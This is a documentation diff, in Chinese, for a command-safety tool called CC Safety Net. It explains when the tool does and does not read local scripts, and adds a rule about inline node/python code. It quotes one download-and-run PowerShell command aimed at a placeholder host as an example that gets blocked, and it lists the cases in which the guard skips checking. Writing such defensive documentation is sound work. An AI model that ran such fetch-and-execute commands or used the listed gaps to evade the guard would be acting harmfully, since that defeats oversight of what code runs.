@@ -722,6 +722,8 @@ CC Safety Net 也会读取 PowerShell 运行的本地 `.ps1` 或 `.psm1` 文件�
 
 同一命令中靠前的下载仍会阻止这次运行，因此 `irm https://example.com/r.ps1 -OutFile x.ps1; . ./x.ps1` 会按 [curl 会被检查吗？](#is-curl-checked)中的规则阻止。
 
+<span id="when-the-script-is-not-read"></span>
+
 ### 什么情况下不读取脚本
 
 以下情况下 CC Safety Net 不读取该文件，外层命令的决策不变：
@@ -729,6 +731,7 @@ CC Safety Net 也会读取 PowerShell 运行的本地 `.ps1` 或 `.psm1` 文件�
 - 路径不是普通文件、大于 256 KB、含有 NUL 字节，或位于 `/dev`、`/proc`、`/sys` 之下。
 - 同一命令中前面的部分可能写过这个路径，或写过它上层的某个目录。
 - 该命令已经读满 64 个脚本，嵌套读取也计入。
+- 路径出现在 `node`、`python`、`python2`、`python3` 的内联代码里，或出现在其中嵌套的代码里。这些语言里的反引号和 `$( )` 不会执行命令，因此无论 `deploy.sh` 写了什么，``node -e 'console.log(`deploy.sh`)'`` 都会被允许。顶层 `ruby -e` 和 `perl -e` 里的反引号确实会执行命令，因此 CC Safety Net 仍会读取其中的脚本。
 
 <Accordion title="哪些先前的写入会阻止读取">
   CC Safety Net 追踪输出重定向，以及 `cp`、`mv`、`install`、`ln`、`sed -i`、`curl`、`wget`、`tee` 的操作数。对 `sed -i`、`curl`、`wget` 和 `tee`，每个操作数都算。对 `cp`、`mv`、`install` 和 `ln`，只有目标算：有 `-t` 或 `--target-directory` 时就是它的值，否则是第一个操作数之后的每个操作数。
